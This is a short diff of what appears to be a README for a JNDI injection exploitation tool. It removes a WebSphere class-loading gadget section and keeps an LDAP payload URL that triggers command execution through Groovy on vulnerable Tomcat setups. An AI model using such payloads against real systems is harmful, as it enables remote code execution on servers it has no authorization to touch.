@@ -39,10 +39,6 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 ldap://127.0.0.1:1389/groovy/command/calc
 ```
 
-## Websphere
-
-通过 com.ibm.ws.client.applicationclient.ClientJ2CCFFactory 构造类加载。
-
 ## jdbcBypass1
 
 JDK版本 < 20
